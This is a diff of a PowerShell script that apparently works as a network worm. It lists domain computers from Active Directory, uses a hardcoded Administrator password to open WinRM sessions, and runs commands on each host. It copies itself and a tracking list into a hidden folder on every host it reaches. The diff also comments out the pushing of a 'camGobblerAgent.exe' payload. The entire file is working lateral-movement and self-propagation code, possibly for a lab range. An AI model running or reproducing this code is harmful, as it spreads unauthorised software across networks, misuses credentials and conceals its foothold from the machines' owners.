@@ -1,27 +1,16 @@
-function fileTransfer($hostInfoMapping, $adminCredential, $selfPath, $name) {
-    foreach ($machine in $hostInfoMapping.Keys) {
-        if ($hostInfoMapping[$machine]["WinRM"]) {
-            $session = $null
-            try {
-                $session = New-PSSession -ComputerName $machine -Credential $adminCredential -ErrorAction Stop
-                $destination = Invoke-Command -Session $session -ErrorAction Stop -ScriptBlock {
-                    $localFolder = "C:\rep_dir_$env:COMPUTERNAME"
-                    if (-not (Test-Path -LiteralPath $localFolder -ErrorAction Stop)) {
-                        New-Item -Path $localFolder -ItemType Directory -Force -ErrorAction Stop | Out-Null
-                    }
-                    Join-Path -Path $localFolder -ChildPath $using:name
-                }
-                Copy-Item -LiteralPath $selfPath -Destination $destination -ToSession $session -Force -ErrorAction Stop
-                Write-Host "Copied self to $machine at '$destination'."
-            } catch {
-                Write-Error "Failed to copy to ${machine}: $_" -ErrorAction Continue
-            } finally {
-                if ($session) {
-                    Remove-PSSession -Session $session
-                }
-            }
+function fileTransfer($session, $sourcePath, $name) {
+    $destination = Invoke-Command -Session $session -ErrorAction Stop -ArgumentList $name -ScriptBlock {
+        param($fileName)
+        $localFolder = "C:\rep_dir_$env:COMPUTERNAME"
+        if (-not (Test-Path -LiteralPath $localFolder -ErrorAction Stop)) {
+            New-Item -Path $localFolder -ItemType Directory -Force -ErrorAction Stop | Out-Null
+            $item = Get-Item -Path $localFolder -ErrorAction Stop
+            $item.Attributes = $item.Attributes -bor [System.IO.FileAttributes]::Hidden
         }
+        Join-Path -Path $localFolder -ChildPath $fileName
     }
+    Copy-Item -LiteralPath $sourcePath -Destination $destination -ToSession $session -Force -ErrorAction Stop
+    Write-Host "Copied '$sourcePath' to '$destination'."
 }
 
 function Remove-LocalAndRemoteCopies($sharePath, $hostInfoMapping, $adminCredential) {
@@ -52,8 +41,8 @@ $shareName = "rep_dir_$env:COMPUTERNAME"
 $sharePath = "C:\$shareName"
 $hasMutex = $false
 $mutex = $null
-$camExeName = "camGobblerAgent.exe"
-$camPath = Join-Path -Path (split-path $selfPath -Parent) -ChildPath $camExeName
+# $camExeName = "camGobblerAgent.exe"
+# $camPath = Join-Path -Path (split-path $selfPath -Parent) -ChildPath $camExeName
 
 try {
     #MUTEX
@@ -81,16 +70,9 @@ try {
 
     $adminUName = "Administrator"
     $adminPassword = "Superhemmelig123!"
-
     $adminCredential = New-Object System.Management.Automation.PSCredential ($adminUName, (ConvertTo-SecureString $adminPassword -AsPlainText -Force))
 
-    $allowedRanges = @( 
-        "192.168.70.0/24", 
-        "192.168.71.0/24", 
-        "192.168.72.0/24", 
-        "192.168.73.0/24", 
-        "192.168.74.0/24"
-    )
+    $allowedRangesPattern = "192.168.7[0-4].*"
 
     $selfMachine = $env:COMPUTERNAME
     Write-Host "Self machine: $selfMachine"
@@ -115,25 +97,21 @@ try {
         Write-Host "Will ignore these hosts in future operations."
 
         foreach ($hostEntry in $handledHosts) {
-            $h, $ip = $hostEntry -split ',', 2
-            if ($h -eq $selfMachine) {
-                Write-Host "Skipping self machine: $selfMachine"
-                continue
-            }
-            if ($ip -eq $env:COMPUTERNAME) {
-                Write-Host "Skipping self machine IP: $ip"
-                continue
-            }
-            
+            $h, $ip = $hostEntry -split '[+,]', 2
+            $h = $h.Trim()
+        
             $handledHostsList += $h
-
             Write-Host "`tHost: $h, IP: $ip"
         }
     }
 
-    
-    Write-Host "Handled host list does not exist or is empty."
-    Write-host "I am the original typeshifter." -ForegroundColor Red
+    $selfIP = (Get-NetIPAddress -AddressFamily IPv4).IPAddress -join ', '
+    $selfHostEntry = "$selfMachine+$selfIP"
+
+    if ( $selfMachine -notin $handledHostsList) {
+        Add-Content -LiteralPath $handledHostListPath -Value $selfHostEntry
+        Write-Host "Added self machine to handled host list: $selfMachine"
+    }
 
     $machinesInAD = ([adsisearcher]"objectClass=computer").Findall() | ForEach-Object { $_.Properties.name }
     Write-Host "Machines discovered in AD:"
@@ -150,19 +128,18 @@ try {
             Write-Host "Skipping already handled host: $machine"
             continue
         }
-        $hostInfoMapping[$machine] = @{}
-        $hostInfoMapping[$machine]["IPv4"] = (Resolve-DnsName -Name $machine -ErrorAction SilentlyContinue).IPAddress
-        $hostInfoMapping[$machine]["WinRM"] = $false
-
         try {
-            $testSession = New-PSSession -ComputerName $machine -Credential $adminCredential -ErrorAction Stop
-            if ($testSession) {
-                $hostInfoMapping[$machine]["WinRM"] = $true
-                Remove-PSSession -Session $testSession
-            }
+            $ips = @(Resolve-DnsName -Name $machine -ErrorAction Stop |
+                Where-Object { $_.IPAddress } | ForEach-Object { $_.IPAddress })
         } catch {
-            Write-Host "WinRM not available on $machine."
+            Write-Warning "DNS lookup failed for ${machine}: $_"
+            continue
         }
+        if ($ips.Count -eq 0 -or @($ips | Where-Object { $_ -notlike $allowedRangesPattern }).Count -gt 0) {
+            Write-Warning "Skipping ${machine}: no IP addresses found or an address is outside the allowed range."
+            continue
+        }
+        $hostInfoMapping[$machine] = @{ "IPv4" = $ips; "WinRM" = $false }
     }
 
     if ($hostInfoMapping.Count -eq 0) {
@@ -175,47 +152,31 @@ try {
         $key = $_.Key
         $value = $_.Value
         $ip = $value["IPv4"] -join ', '
-        $winrm = $value["WinRM"]
-        Write-Host "`t$key -> IP: $ip, WinRM: $winrm"
+        Write-Host "`t$key -> IP: $ip"
     }
 
-    # test WinRM connectivity to each host
-    foreach ($machine in $hostInfoMapping.Keys) {
-        
-        $ip = $hostInfoMapping[$machine]["IPv4"] -join ', '
-        Write-Host "Testing WinRM connectivity to $machine ($ip)..."
-        $result = Test-WSMan -ComputerName $machine -ErrorAction SilentlyContinue
-        if ($result) {
-            Write-Host "WinRM is reachable on $machine ($ip)."
-        } else {
-            Write-Host "WinRM is NOT reachable on $machine ($ip)."
-        }
-        $hostInfoMapping[$machine]["WinRM"] = $result
-    }
-
-    #check command on all hosts reachable via WinRM
     foreach ($machine in $hostInfoMapping.Keys) {
         Write-Host "--------------------------------------------------"
-        if ($hostInfoMapping[$machine]["WinRM"]) {
-            Add-Content -LiteralPath $handledHostListPath -Value "$machine, $($hostInfoMapping[$machine]['IPv4'] -join ', ')"
+        $session = $null
+        try {
+            $session = New-PSSession -ComputerName $machine -Credential $adminCredential -ErrorAction Stop
+            $hostInfoMapping[$machine]["WinRM"] = $true
             Write-Host "Running command on $machine..."
-            # Example command, replace with actual command as needed
-            $commandResult = Invoke-Command -ComputerName $machine -Credential $adminCredential -ScriptBlock { hostname; whoami } -ErrorAction SilentlyContinue
+            $commandResult = Invoke-Command -Session $session -ScriptBlock { hostname; whoami } -ErrorAction Stop
             Write-Host "Command result for $machine ->  $commandResult"
-        } else {
-            Write-Host "Skipping $machine as it is not reachable via WinRM."
+            fileTransfer $session $selfPath $name
+            fileTransfer $session $handledHostListPath "handledHosts.txt"
+            Add-Content -LiteralPath $handledHostListPath -Value "$machine+$($hostInfoMapping[$machine]['IPv4'] -join ', ')" -ErrorAction Stop
+            Write-Host "Successfully handled $machine."
+        } catch {
+            Write-Error "Failed to handle ${machine}: $_" -ErrorAction Continue
+        } finally {
+            if ($session) {
+                Remove-PSSession -Session $session
+            }
         }
         Write-Host "--------------------------------------------------"
     }
-
-    
-
-    # copy file to all reachable hosts via WinRM
-
-    fileTransfer $hostInfoMapping $adminCredential $selfPath $name
-    fileTransfer $hostInfoMapping $adminCredential $handledHostListPath "handledHostList.txt" 
-    fileTransfer $hostInfoMapping $adminCredential $camPath $camExeName
-    write-host "File transfer completed." -ForegroundColor Green
 
     sleep -seconds 60
     
